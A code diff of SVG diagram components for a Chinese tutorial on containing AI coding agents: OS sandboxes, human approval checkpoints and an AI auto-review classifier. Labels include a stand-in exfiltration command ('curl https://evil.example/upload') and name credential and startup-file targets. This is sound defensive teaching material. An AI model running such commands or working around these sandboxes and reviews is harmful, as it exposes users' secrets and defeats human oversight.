-          : '风险：脚本可直接修改 .git/hooks，下次提交代码时自动触发恶意指令'}
+      <text x="48" y="294" fill="var(--color-text-secondary)" fontSize="9.3" fontFamily={FONT}>
+        防止沙箱里的脚本改写权限配置给自己放权
       </text>
 
-      {/* Center Wall: Kernel Isolation Barrier */}
-      <rect
-        x="414"
-        y="66"
-        width="136"
-        height="262"
-        rx="16"
-        fill={isSandboxed ? accentSoft : 'var(--color-bg-surface)'}
-        stroke={isSandboxed ? accent : 'var(--color-border-strong)'}
-        strokeWidth={isSandboxed ? '1.8' : '1'}
-        strokeDasharray={isSandboxed ? undefined : '5 5'}
-      />
-      <text
-        x="482"
-        y="98"
-        textAnchor="middle"
-        fill={isSandboxed ? accent : 'var(--color-text-muted)'}
-        fontSize="11.2"
-        fontWeight="800"
-        fontFamily={FONT}
-      >
-        {isSandboxed ? '操作系统隔离墙' : '没有内核边界'}
+      {/* Center: OS Kernel Wall */}
+      <rect x="372" y="64" width="174" height="266" rx="16" fill={accentSoft} stroke={accent} strokeWidth="1.6" />
+      <text x="459" y="90" textAnchor="middle" fill={accent} fontSize="11" fontWeight="800" fontFamily={FONT}>
+        操作系统隔离墙
       </text>
-      <text
-        x="482"
-        y="118"
-        textAnchor="middle"
-        fill="var(--color-text-secondary)"
-        fontSize="9.3"
-        fontFamily={FONT}
-      >
-        {isSandboxed ? '内核强制执行' : '只查过命令字面'}
+      <text x="459" y="108" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="9.1" fontFamily={FONT}>
+        缺依赖直接拒绝启动
       </text>
 
-      {/* OS Primitives Pills inside Center Wall */}
       {[
-        { y: 140, title: 'macOS', sub: 'Seatbelt 沙箱' },
-        { y: 194, title: 'Linux / WSL2', sub: 'bwrap / Landlock / seccomp' },
-        { y: 248, title: '出站网络', sub: '禁网或域名代理' },
+        { y: 120, title: 'macOS', sub: 'Seatbelt 系统沙箱' },
+        { y: 169, title: 'Linux / WSL2', sub: 'bwrap / Landlock 隔离' },
+        { y: 218, title: 'Windows (DSH)', sub: '系统受限令牌（ACL）' },
+        { y: 267, title: '远端 / 外网', sub: '远端沙箱 · 域名代理' },
       ].map((p) => (
-        <g key={p.title} opacity={isSandboxed ? 1 : 0.45}>
-          <rect x="420" y={p.y} width="124" height="44" rx="10" fill="var(--color-bg-nested)" />
-          <text x="482" y={p.y + 18} textAnchor="middle" fill="var(--color-text-primary)" fontSize="9.6" fontWeight="800" fontFamily={FONT}>
+        <g key={p.title}>
+          <rect x="382" y={p.y} width="154" height="42" rx="10" fill="var(--color-bg-nested)" />
+          <text x="459" y={p.y + 17} textAnchor="middle" fill="var(--color-text-primary)" fontSize="9.6" fontWeight="800" fontFamily={FONT}>
             {p.title}
           </text>
-          <text x="482" y={p.y + 34} textAnchor="middle" fill="var(--color-text-muted)" fontSize="8.3" fontFamily={FONT}>
+          <text x="459" y={p.y + 33} textAnchor="middle" fill="var(--color-text-muted)" fontSize="8.6" fontFamily={FONT}>
             {p.sub}
           </text>
         </g>
       ))}
 
-      {/* Right Zone: Host Sensitive Resources & External Network */}
-      <rect x="574" y="66" width="326" height="262" rx="18" fill="var(--color-bg-nested)" />
-      <rect x="590" y="80" width="136" height="24" rx="12" fill={dangerSoft} />
-      <text x="658" y="95.5" textAnchor="middle" fill={danger} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
-        电脑敏感区与外部网络
-      </text>
-
-      {[
-        {
-          y: 118,
-          title: '个人私钥与云凭证',
-          path: '~/.ssh/  ~/.aws/  ~/.npmrc',
-          blockedText: '写入已被拦截；读取需另配 Deny 规则',
-          blockedTone: 'warn' as const,
-          exposedText: '脚本可直接读取或覆盖你的个人密钥',
-        },
-        {
-          y: 188,
-          title: '终端启动脚本与系统配置',
-          path: '~/.zshrc  ~/.bashrc  /etc/*',
-          blockedText: '内核直接拒写（如 EACCES / EROFS / EPERM）',
-          blockedTone: 'ok' as const,
-          exposedText: '脚本可往启动文件写入后门长期潜伏',
-        },
-        {
-          y: 258,
-          title: '未授权外部网址',
-          path: 'curl https://evil.example/upload',
-          blockedText: '默认禁网，或本地代理拒绝非白名单域名',
-          blockedTone: 'ok' as const,
-          exposedText: '脚本把代码和环境变量静默发给攻击者',
-        },
-      ].map((item) => (
-        <g key={item.title}>
-          <rect
-            x="590"
-            y={item.y}
-            width="294"
-            height="58"
-            rx="11"
-            fill={isSandboxed ? 'var(--color-bg-surface)' : dangerSoft}
-          />
-          <text x="604" y={item.y + 19} fill="var(--color-text-primary)" fontSize="10.4" fontWeight="800" fontFamily={FONT}>
-            {item.title}
-          </text>
-          <text x="872" y={item.y + 19} textAnchor="end" fill="var(--color-text-muted)" fontSize="8.8" fontFamily={MONO}>
-            {item.path}
-          </text>
-          <text
-            x="604"
-            y={item.y + 42}
-            fill={isSandboxed ? (item.blockedTone === 'warn' ? warn : ok) : danger}
-            fontSize="9.3"
-            fontWeight="700"
-            fontFamily={FONT}
-          >
-            {isSandboxed
-              ? `${item.blockedTone === 'warn' ? '注意：' : '已拦住：'}${item.blockedText}`
-              : `直接暴露：${item.exposedText}`}
+      {/* Blocked crosses between left box and OS wall */}
+      {[145, 215, 285].map((yPos) => (
+        <g key={yPos}>
+          <line x1="348" y1={yPos} x2="370" y2={yPos} stroke={danger} strokeWidth="2" />
+          <circle cx="372" cy={yPos} r="7.5" fill={danger} />
+          <text x="372" y={yPos + 3.2} textAnchor="middle" fill="var(--color-btn-primary-text)" fontSize="9.6" fontWeight="800" fontFamily={FONT}>
+            ×
           </text>
         </g>
       ))}
 
-      {/* Arrows across the center wall */}
-      {[148, 218, 286].map((yPos) =>
-        isSandboxed ? (
-          <g key={yPos}>
-            <line x1="390" y1={yPos} x2="412" y2={yPos} stroke={danger} strokeWidth="2" />
-            <circle cx="414" cy={yPos} r="7" fill={danger} />
-            <text x="414" y={yPos + 3.2} textAnchor="middle" fill="#ffffff" fontSize="9.5" fontWeight="800" fontFamily={FONT}>
-              ×
-            </text>
-          </g>
-        ) : (
-          <line
-            key={yPos}
-            x1="390"
-            y1={yPos}
-            x2="582"
-            y2={yPos}
-            stroke={danger}
-            strokeWidth="1.8"
-            strokeDasharray="5 3"
-            markerEnd={`url(#${arrBad})`}
-          />
-        ),
-      )}
+      {/* Right: Host Sensitive Area (showing both blocked & unsandboxed risk at once) */}
+      <rect x="566" y="64" width="334" height="266" rx="16" fill="var(--color-bg-nested)" />
+      <rect x="580" y="78" width="150" height="24" rx="12" fill={dangerSoft} />
+      <text x="655" y="94" textAnchor="middle" fill={danger} fontSize="10" fontWeight="800" fontFamily={FONT}>
+        被隔离在墙外的敏感目标
+      </text>
+      <text x="886" y="94" textAnchor="end" fill="var(--color-text-muted)" fontSize="9" fontFamily={FONT}>
+        无沙箱时全部直接暴露
+      </text>
 
-      {/* Bottom Scope Clarification */}
-      <rect x="20" y="344" width="880" height="38" rx="10" fill="var(--color-bg-nested)" />
-      <text x="460" y="367" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="10.2" fontWeight="600" fontFamily={FONT}>
-        记住一句分工：权限审批管“能不能启动命令”，OS 沙箱管“就算启动了，它物理上最多能碰到哪些文件和网络”
+      {[
+        {
+          y: 114,
+          title: '个人私钥与云凭证',
+          path: '~/.ssh/  ~/.aws/',
+          okLine: '有沙箱：禁止写入（读权限须另加禁止规则并断外网）',
+          riskLine: '无沙箱：脚本可直接读走或改坏你的个人密钥',
+          tone: 'warn' as const,
+        },
+        {
+          y: 184,
+          title: '终端启动脚本与系统目录',
+          path: '~/.zshrc  /etc/*',
+          okLine: '有沙箱：操作系统内核直接拒绝写入',
+          riskLine: '无沙箱：脚本可写入后门，每次开终端自动触发',
+          tone: 'ok' as const,
+        },
+        {
+          y: 254,
+          title: '未授权外部网址',
+          path: 'curl evil.example',
+          okLine: '有沙箱：默认禁网，或本地代理拦下非白名单域名',
+          riskLine: '无沙箱：脚本把源码和环境变量静默发往外网',
+          tone: 'ok' as const,
+        },
+      ].map((item) => (
+        <g key={item.title}>
+          <rect x="580" y={item.y} width="306" height="62" rx="11" fill="var(--color-bg-surface)" />
+          <text x="592" y={item.y + 18} fill="var(--color-text-primary)" fontSize="10.2" fontWeight="800" fontFamily={FONT}>
+            {item.title}
+          </text>
+          <text x="876" y={item.y + 18} textAnchor="end" fill="var(--color-text-muted)" fontSize="8.8" fontFamily={MONO}>
+            {item.path}
+          </text>
+          <text x="592" y={item.y + 36} fill={item.tone === 'warn' ? warn : ok} fontSize="9" fontWeight="700" fontFamily={FONT}>
+            ✓ {item.okLine}
+          </text>
+          <text x="592" y={item.y + 52} fill={danger} fontSize="8.8" fontFamily={FONT}>
+            × {item.riskLine}
+          </text>
+        </g>
+      ))}
+
+      {/* Bottom Temporary Escalation Strip */}
+      <rect x="20" y="344" width="880" height="90" rx="14" fill="var(--color-bg-nested)" />
+      <text x="36" y="368" fill="var(--color-text-primary)" fontSize="10.6" fontWeight="800" fontFamily={FONT}>
+        真需要超出沙箱怎么办（例如操作 Docker 或装系统依赖）？—— 单次申请、人工确认、用完恢复原限制
+      </text>
+
+      <rect x="36" y="380" width="144" height="42" rx="10" fill={okSoft} />
+      <text x="108" y="398" textAnchor="middle" fill={ok} fontSize="10" fontWeight="800" fontFamily={MONO}>
+        read-only
+      </text>
+      <text x="108" y="414" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="8.8" fontFamily={FONT}>
+        只能读，最安全
+      </text>
+
+      <line x1="182" y1="401" x2="210" y2="401" stroke={dsh} strokeWidth="1.8" markerEnd={`url(#${arrStep})`} />
+
+      <rect x="214" y="380" width="176" height="42" rx="10" fill={dshSoft} />
+      <text x="302" y="398" textAnchor="middle" fill={dsh} fontSize="10" fontWeight="800" fontFamily={MONO}>
+        workspace-write
+      </text>
+      <text x="302" y="414" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="8.8" fontFamily={FONT}>
+        只允许改当前项目和临时区
+      </text>
+
+      <line x1="392" y1="401" x2="420" y2="401" stroke={dsh} strokeWidth="1.8" markerEnd={`url(#${arrStep})`} />
+
+      <rect x="424" y="380" width="176" height="42" rx="10" fill={warnSoft} />
+      <text x="512" y="398" textAnchor="middle" fill={warn} fontSize="10" fontWeight="800" fontFamily={MONO}>
+        danger-full-access
+      </text>
+      <text x="512" y="414" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="8.8" fontFamily={FONT}>
+        仅限单次必需操作
+      </text>
+
+      <rect x="614" y="380" width="270" height="42" rx="10" fill="var(--color-bg-surface)" />
+      <text x="628" y="397" fill="var(--color-text-primary)" fontSize="9.2" fontWeight="700" fontFamily={FONT}>
+        CC：显式传 dangerouslyDisableSandbox
+      </text>
+      <text x="628" y="413" fill="var(--color-text-secondary)" fontSize="9" fontFamily={FONT}>
+        DSH：传目标级别 + 写明理由，仅本次生效
       </text>
     </svg>
   );
 }
 
 /* ==========================================================================
-   9.3 HITL Checkpoint Suspend & Resume Timeline (920 × 396)
+   9.4 All-at-Once Human Approval: Local vs Cross-Day Backend HITL (920 × 496)
    ========================================================================== */
-export type HitlViewMode = 'safe' | 'pitfall';
-
-export function HitlLifecycleSvg({ mode }: { mode: HitlViewMode }) {
+export function HumanApprovalSvg() {
   const uid = useId().replace(/:/g, '');
-  const isSafe = mode === 'safe';
 
+  const cc = 'var(--color-brand-claude)';
+  const ccSoft = 'var(--color-brand-claude-soft)';
+  const dsh = 'var(--color-brand-deepseek)';
+  const dshSoft = 'var(--color-brand-deepseek-soft)';
   const ok = 'var(--color-success)';
   const okSoft = 'var(--color-success-soft)';
   const warn = 'var(--color-warning)';
   const warnSoft = 'var(--color-warning-soft)';
   const danger = 'var(--color-danger)';
   const dangerSoft = 'var(--color-danger-soft)';
-  const dsh = 'var(--color-brand-deepseek)';
-  const dshSoft = 'var(--color-brand-deepseek-soft)';
+  const accent = 'var(--color-accent)';
+  const accentSoft = 'var(--color-accent-soft)';
   const muted = 'var(--color-text-muted)';
 
-  const arrBlue = `p04-hitl-b-${uid}`;
-  const arrOk = `p04-hitl-ok-${uid}`;
-  const arrWarn = `p04-hitl-w-${uid}`;
+  const arrStep = `p04-s4-step-${uid}`;
+
+  const hitlSteps = [
+    {
+      x: 34,
+      w: 196,
+      badge: '① 今天 18:00',
+      title: '走到 interrupt() 暂停',
+      line1: '抛出中断信号退出函数',
+      line2: '把待审摘要交出给外层',
+      color: dsh,
+      soft: dshSoft,
+    },
+    {
+      x: 252,
+      w: 196,
+      badge: '② 存档释放内存',
+      title: '写入 Checkpointer',
+      line1: '按 thread_id 存进数据库',
+      line2: '结束请求，发版重启不丢',
+      color: warn,
+      soft: warnSoft,
+    },
+    {
+      x: 470,
+      w: 196,
+      badge: '③ 次日 09:30',
+      title: '审批人点击“同意”',
+      line1: '传 Command(resume=...)',
+      line2: '凭原 thread_id 读回存档',
+      color: ok,
+      soft: okSoft,
+    },
+    {
+      x: 688,
+      w: 198,
+      badge: '④ 恢复执行',
+      title: '重跑当前这一步',
+      line1: '从第 1 行重跑到 interrupt()',
+      line2: '直接拿到“同意”继续往下走',
+      color: accent,
+      soft: accentSoft,
+    },
+  ];
 
   return (
     <svg
-      viewBox="0 0 920 396"
+      viewBox="0 0 920 496"
       className="h-auto w-full select-none"
       role="img"
-      aria-label="人工审批存档与读档恢复时序图：以财务退款审批为例，展示节点遇到 interrupt() 后存盘并释放内存，待审批人第二天同意后读档重跑节点的过程"
+      aria-label="人工审批全景图：上半区对比本机终端 Claude Code 与 DeepSeek Harness 的交互审批机制，下半区展示后台服务跨天审批的存档恢复四步流程以及先审后做与审批前扣款的正反对比"
     >
       <defs>
-        <marker id={arrBlue} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
-          <path d="M 1 1 L 9 5 L 1 9 z" fill={dsh} />
-        </marker>
-        <marker id={arrOk} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
-          <path d="M 1 1 L 9 5 L 1 9 z" fill={ok} />
-        </marker>
-        <marker id={arrWarn} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
-          <path d="M 1 1 L 9 5 L 1 9 z" fill={warn} />
+        <marker id={arrStep} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
+          <path d="M 1 1 L 9 5 L 1 9 z" fill={muted} />
         </marker>
       </defs>
 
-      {/* Top Mode Banner */}
-      <rect x="20" y="12" width="880" height="38" rx="11" fill={isSafe ? okSoft : dangerSoft} />
-      <text
-        x="460"
-        y="35"
-        textAnchor="middle"
-        fill={isSafe ? ok : danger}
-        fontSize="11.2"
-        fontWeight="800"
-        fontFamily={FONT}
-      >
-        {isSafe
-          ? '正确写法：先发起审批中断，等经理批准后再执行打款——读档重跑时钱只退一次'
-          : '常见踩坑：把打款代码误写在 interrupt() 之前——第二天读档从步骤开头重跑，导致重复打款两次！'}
+      {/* Top Half: Scenario A - Local Terminal Approval */}
+      <rect x="20" y="12" width="880" height="152" rx="16" fill="var(--color-bg-nested)" />
+      <rect x="34" y="24" width="178" height="24" rx="12" fill={accentSoft} />
+      <text x="123" y="40" textAnchor="middle" fill={accent} fontSize="10" fontWeight="800" fontFamily={FONT}>
+        场景 A · 本机交互审批（秒级）
+      </text>
+      <text x="224" y="40" fill="var(--color-text-secondary)" fontSize="10" fontWeight="600" fontFamily={FONT}>
+        人就在屏幕前，重点是看懂风险、尊重人的操作、留清记录、无人在场默认拒绝
       </text>
 
-      {/* 3 Horizontal Swimlane Backgrounds */}
-      {[
-        { y: 66, h: 90, label: 'Agent 运行时', sub: '执行步骤代码', tagBg: dshSoft, tagFg: dsh },
-        { y: 170, h: 80, label: '存档数据库', sub: 'Checkpointer', tagBg: warnSoft, tagFg: warn },
-        { y: 264, h: 74, label: '审批人手机/网页', sub: '人工确认界面', tagBg: okSoft, tagFg: ok },
-      ].map((lane) => (
-        <g key={lane.label}>
-          <rect x="20" y={lane.y} width="880" height={lane.h} rx="14" fill="var(--color-bg-nested)" />
-          <rect x="34" y={lane.y + 14} width="108" height="24" rx="12" fill={lane.tagBg} />
-          <text x="88" y={lane.y + 30} textAnchor="middle" fill={lane.tagFg} fontSize="10" fontWeight="800" fontFamily={FONT}>
-            {lane.label}
+      <rect x="34" y="58" width="416" height="94" rx="12" fill={ccSoft} />
+      <rect x="46" y="68" width="94" height="20" rx="10" fill="var(--color-bg-nested)" />
+      <text x="93" y="81.5" textAnchor="middle" fill={cc} fontSize="9.4" fontWeight="800" fontFamily={FONT}>
+        Claude Code
+      </text>
+      <text x="150" y="82" fill="var(--color-text-primary)" fontSize="10" fontWeight="800" fontFamily={FONT}>
+        风险解释 + 人的决定优先
+      </text>
+      <text x="46" y="104" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 弹窗附轻量模型生成的低/中/高风险说明，复杂命令不用靠猜
+      </text>
+      <text x="46" y="122" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 弹窗、Hook、分类器并行，一旦用户操作弹窗，后台自动判断立刻作废
+      </text>
+      <text x="46" y="140" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • CI 无头环境（dontAsk）自动拒绝所有需要问人的操作
+      </text>
+
+      <rect x="470" y="58" width="416" height="94" rx="12" fill={dshSoft} />
+      <rect x="482" y="68" width="120" height="20" rx="10" fill="var(--color-bg-nested)" />
+      <text x="542" y="81.5" textAnchor="middle" fill={dsh} fontSize="9.4" fontWeight="800" fontFamily={FONT}>
+        DeepSeek Harness
+      </text>
+      <text x="612" y="82" fill="var(--color-text-primary)" fontSize="10" fontWeight="800" fontFamily={FONT}>
+        成对记账 + 单次有效
+      </text>
+      <text x="482" y="104" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 每次审批在日志里成对写入 approval/asked 与 approval/decided 便于审计
+      </text>
+      <text x="482" y="122" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 批准严格只对这一次调用有效（allowed-once），取消时迟到结果作废
+      </text>
+      <text x="482" y="140" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 找不到审批人、界面报错或策略为 never，一律默认拒绝
+      </text>
+
+      {/* Bottom Half: Scenario B - Backend Cross-Day HITL */}
+      <rect x="20" y="178" width="880" height="306" rx="16" fill="var(--color-bg-nested)" />
+      <rect x="34" y="190" width="214" height="24" rx="12" fill={warnSoft} />
+      <text x="141" y="206" textAnchor="middle" fill={warn} fontSize="10" fontWeight="800" fontFamily={FONT}>
+        场景 B · 后台跨天审批（LangGraph HITL）
+      </text>
+      <text x="260" y="206" fill="var(--color-text-secondary)" fontSize="10" fontWeight="600" fontFamily={FONT}>
+        不能用内存干等明天同意，必须“存档下班 → 明天读档重跑当前步骤”
+      </text>
+
+      {/* 4 Steps Row */}
+      {hitlSteps.map((st, idx) => (
+        <g key={st.badge}>
+          <rect x={st.x} y="226" width={st.w} height="82" rx="12" fill={st.soft} />
+          <rect x={st.x + 10} y="236" width="88" height="20" rx="10" fill="var(--color-bg-nested)" />
+          <text x={st.x + 54} y="249.5" textAnchor="middle" fill={st.color} fontSize="9.2" fontWeight="800" fontFamily={FONT}>
+            {st.badge}
           </text>
-          <text x="88" y={lane.y + 54} textAnchor="middle" fill="var(--color-text-muted)" fontSize="9" fontFamily={FONT}>
-            {lane.sub}
+          <text x={st.x + 12} y="273" fill="var(--color-text-primary)" fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+            {st.title}
           </text>
+          <text x={st.x + 12} y="290" fill="var(--color-text-secondary)" fontSize="9.1" fontFamily={FONT}>
+            {st.line1}
+          </text>
+          <text x={st.x + 12} y="303" fill="var(--color-text-muted)" fontSize="8.9" fontFamily={FONT}>
+            {st.line2}
+          </text>
+          {idx < hitlSteps.length - 1 && (
+            <line
+              x1={st.x + st.w + 2}
+              y1="267"
+              x2={hitlSteps[idx + 1].x - 4}
+              y2="267"
+              stroke={muted}
+              strokeWidth="1.6"
+              markerEnd={`url(#${arrStep})`}
+            />
+          )}
         </g>
       ))}
 
-      {/* Step 1: First Run -> Hit interrupt() */}
-      <rect
-        x="156"
-        y="78"
-        width="222"
-        height="66"
-        rx="12"
-        fill={isSafe ? 'var(--color-bg-surface)' : dangerSoft}
-        stroke={isSafe ? 'none' : danger}
-        strokeWidth="1.2"
-      />
-      <text x="170" y="98" fill={isSafe ? dsh : danger} fontSize="9.2" fontWeight="800" fontFamily={FONT}>
-        今天 18:00 · 第 1 趟执行
+      {/* Side-by-Side Safe vs Pitfall */}
+      <rect x="34" y="322" width="416" height="106" rx="12" fill={okSoft} stroke={ok} strokeWidth="1.3" />
+      <text x="48" y="344" fill={ok} fontSize="10.6" fontWeight="800" fontFamily={FONT}>
+        ✓ 正确写法：先调用 interrupt()，获批后再执行扣款/发版
       </text>
-      <text x="170" y="116" fill="var(--color-text-primary)" fontSize="10.2" fontWeight="700" fontFamily={FONT}>
-        {isSafe ? '1. 准备退款单摘要 → interrupt()' : '1. 先打款(第1次) → interrupt()'}
+      <text x="48" y="366" fill="var(--color-text-primary)" fontSize="9.6" fontWeight="700" fontFamily={MONO}>
+        准备摘要 → interrupt() → 批准后调扣款接口
       </text>
-      <text x="170" y="133" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={FONT}>
-        暂停步骤，把待审内容交出去
+      <text x="48" y="388" fill="var(--color-text-secondary)" fontSize="9.5" fontFamily={FONT}>
+        今天走到 interrupt() 存盘退出；明天从头重跑这一步时，
+      </text>
+      <text x="48" y="407" fill="var(--color-text-secondary)" fontSize="9.5" fontFamily={FONT}>
+        interrupt() 直接返回“同意”，扣款严格只执行 1 次。
       </text>
 
-      {/* Down arrow: Runtime -> Checkpointer */}
-      <line x1="266" y1="144" x2="266" y2="178" stroke={warn} strokeWidth="1.8" markerEnd={`url(#${arrWarn})`} />
-
-      {/* Step 2: Checkpointer Persist & Release Memory */}
-      <rect x="156" y="184" width="236" height="52" rx="11" fill={warnSoft} />
-      <text x="170" y="205" fill={warn} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
-        2. 存进数据库（记下 thread_id）
+      <rect x="470" y="322" width="416" height="106" rx="12" fill={dangerSoft} stroke={danger} strokeWidth="1.3" />
+      <text x="484" y="344" fill={danger} fontSize="10.6" fontWeight="800" fontFamily={FONT}>
+        × 常见错误：把扣款写在 interrupt() 之前，或套 try/catch
       </text>
-      <text x="170" y="223" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={FONT}>
-        完整进度落盘，服务器释放内存下班
+      <text x="484" y="366" fill="var(--color-text-primary)" fontSize="9.6" fontWeight="700" fontFamily={MONO}>
+        先扣款(第1次) → interrupt() → 次日重跑再扣(第2次!)
       </text>
-
-      {/* Idle Gap in Runtime */}
-      <rect
-        x="398"
-        y="86"
-        width="170"
-        height="50"
-        rx="11"
-        fill="var(--color-bg-surface)"
-        stroke="var(--color-border-strong)"
-        strokeWidth="1"
-        strokeDasharray="4 4"
-      />
-      <text x="483" y="108" textAnchor="middle" fill="var(--color-text-muted)" fontSize="10" fontWeight="700" fontFamily={FONT}>
-        服务器零内存等待
+      <text x="484" y="388" fill="var(--color-text-secondary)" fontSize="9.5" fontFamily={FONT}>
+        ① 恢复时当前步骤从头重跑，前面非幂等操作会被重复执行两遍；
       </text>
-      <text x="483" y="125" textAnchor="middle" fill="var(--color-text-muted)" fontSize="9" fontFamily={FONT}>
-        过夜 / 重启 / 发版都不丢进度
+      <text x="484" y="407" fill="var(--color-text-secondary)" fontSize="9.5" fontFamily={FONT}>
+        ② 用宽泛 try/catch 包住 interrupt() 会吞掉中断信号，导致审批失效。
       </text>
 
-      {/* Down arrow to Human */}
-      <line x1="392" y1="210" x2="430" y2="274" stroke={ok} strokeWidth="1.6" strokeDasharray="4 3" markerEnd={`url(#${arrOk})`} />
-
-      {/* Step 3: Human Reviews & Approves */}
-      <rect x="424" y="276" width="224" height="50" rx="11" fill={okSoft} />
-      <text x="438" y="297" fill={ok} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
-        3. 第二天 09:30 经理点击“同意”
-      </text>
-      <text x="438" y="315" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={MONO}>
-        Command(resume=&#123; approved: true &#125;)
-      </text>
-
-      {/* Up arrow: Human -> Checkpointer -> Runtime */}
-      <line x1="648" y1="296" x2="684" y2="238" stroke={ok} strokeWidth="1.8" markerEnd={`url(#${arrOk})`} />
-
-      <rect x="652" y="184" width="228" height="52" rx="11" fill="var(--color-bg-surface)" />
-      <text x="666" y="205" fill="var(--color-text-primary)" fontSize="10.2" fontWeight="800" fontFamily={FONT}>
-        4. 按原 thread_id 读回存档
-      </text>
-      <text x="666" y="223" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={FONT}>
-        还原上下文，并把“同意”送进中断点
-      </text>
-
-      <line x1="766" y1="184" x2="766" y2="150" stroke={dsh} strokeWidth="1.8" markerEnd={`url(#${arrBlue})`} />
-
-      {/* Step 4: Second Run (Resume from top of node) */}
-      <rect
-        x="588"
-        y="78"
-        width="292"
-        height="66"
-        rx="12"
-        fill={isSafe ? okSoft : dangerSoft}
-        stroke={isSafe ? ok : danger}
-        strokeWidth="1.4"
-      />
-      <text x="602" y="98" fill={isSafe ? ok : danger} fontSize="9.2" fontWeight="800" fontFamily={FONT}>
-        第二天 09:30 · 仅重跑当前节点（不重跑前序步骤）
-      </text>
-      <text x="602" y="116" fill="var(--color-text-primary)" fontSize="10.2" fontWeight="700" fontFamily={FONT}>
-        {isSafe ? 'interrupt() 返回同意 → 执行打款(仅1次)' : '先打款(第2次重复!) → interrupt() 返回同意'}
-      </text>
-      <text x="602" y="133" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={FONT}>
-        {isSafe ? '安全完成退款，不会多扣一分钱' : '事故：非幂等操作在重跑节点时被执行了两遍'}
-      </text>
-
-      {/* Bottom Note */}
-      <rect x="20" y="350" width="880" height="34" rx="10" fill="var(--color-bg-nested)" />
-      <text x="460" y="371" textAnchor="middle" fill={muted} fontSize="10" fontWeight="600" fontFamily={FONT}>
-        本机终端工具（Claude Code / Codex）只需短暂弹窗等待；线上异步审批（LangGraph 等）必须靠“存档 + 读档”跨天续跑
+      {/* Bottom Rule Note */}
+      <rect x="34" y="440" width="852" height="32" rx="9" fill="var(--color-bg-surface)" />
+      <text x="460" y="460" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="9.6" fontWeight="600" fontFamily={FONT}>
+        另外注意：同一步里若有多个 interrupt()，每次执行的先后顺序必须保持固定，否则恢复结果会错位
       </text>
     </svg>
   );
 }
 
 /* ==========================================================================
-   9.4 Defense-in-Depth Layers & Attack Interception Matrix (920 × 388)
+   9.5 AI Auto Review & Circuit Breaker (920 × 422)
    ========================================================================== */
-export function DefenseInDepthSvg() {
+export function AiAutoReviewSvg() {
+  const cc = 'var(--color-brand-claude)';
+  const ccSoft = 'var(--color-brand-claude-soft)';
+  const dsh = 'var(--color-brand-deepseek)';
+  const dshSoft = 'var(--color-brand-deepseek-soft)';
+  const ok = 'var(--color-success)';
+  const warn = 'var(--color-warning)';
+  const danger = 'var(--color-danger)';
+
+  return (
+    <svg
+      viewBox="0 0 920 422"
+      className="h-auto w-full select-none"
+      role="img"
+      aria-label="AI 自动审核示意图：展示删除主模型解释和思考、只审核客观调用记录的核心做法，并对照 Claude Code 两段式分类器与 DeepSeek Harness 三级风险审核"
+    >
+      {/* Top Principle */}
+      <rect x="20" y="12" width="880" height="40" rx="12" fill="var(--color-accent-soft)" />
+      <text x="460" y="36" textAnchor="middle" fill="var(--color-accent)" fontSize="11.2" fontWeight="800" fontFamily={FONT}>
+        核心原则：不让主模型替自己辩护 —— 送审前删掉主模型的文字解释和思考，只留“用户说过的话 + 实际调用的工具和参数”
+      </text>
+
+      {/* Left: Claude Code Auto Mode */}
+      <rect x="20" y="66" width="432" height="292" rx="16" fill={ccSoft} />
+      <rect x="36" y="80" width="102" height="24" rx="12" fill="var(--color-bg-nested)" />
+      <text x="87" y="96" textAnchor="middle" fill={cc} fontSize="10" fontWeight="800" fontFamily={FONT}>
+        Claude Code
+      </text>
+      <text x="148" y="96" fill="var(--color-text-primary)" fontSize="11" fontWeight="800" fontFamily={FONT}>
+        Auto Mode：先快筛，可疑再细审
+      </text>
+
+      <rect x="36" y="116" width="400" height="54" rx="11" fill="var(--color-bg-nested)" />
+      <text x="48" y="136" fill={cc} fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        1. 删掉主模型辩解，带上用户要求与禁止规则
+      </text>
+      <text x="48" y="155" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        只读工具直接过；泛泛说“完全信任”不算授权，随口说“别 push”立刻生效
+      </text>
+
+      <rect x="36" y="180" width="194" height="78" rx="11" fill="var(--color-bg-nested)" />
+      <text x="48" y="200" fill={warn} fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        第 1 步 · 快速粗筛
+      </text>
+      <text x="48" y="219" fill="var(--color-text-secondary)" fontSize="9.3" fontFamily={FONT}>
+        只吐极短结论，速度快、成本低
+      </text>
+      <text x="48" y="238" fill={ok} fontSize="9.3" fontWeight="700" fontFamily={FONT}>
+        确认安全 → 直接放行
+      </text>
+
+      <rect x="242" y="180" width="194" height="78" rx="11" fill="var(--color-bg-nested)" />
+      <text x="254" y="200" fill={danger} fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        第 2 步 · 仔细复核
+      </text>
+      <text x="254" y="219" fill="var(--color-text-secondary)" fontSize="9.3" fontFamily={FONT}>
+        只有第 1 步拦下的才进这里
+      </text>
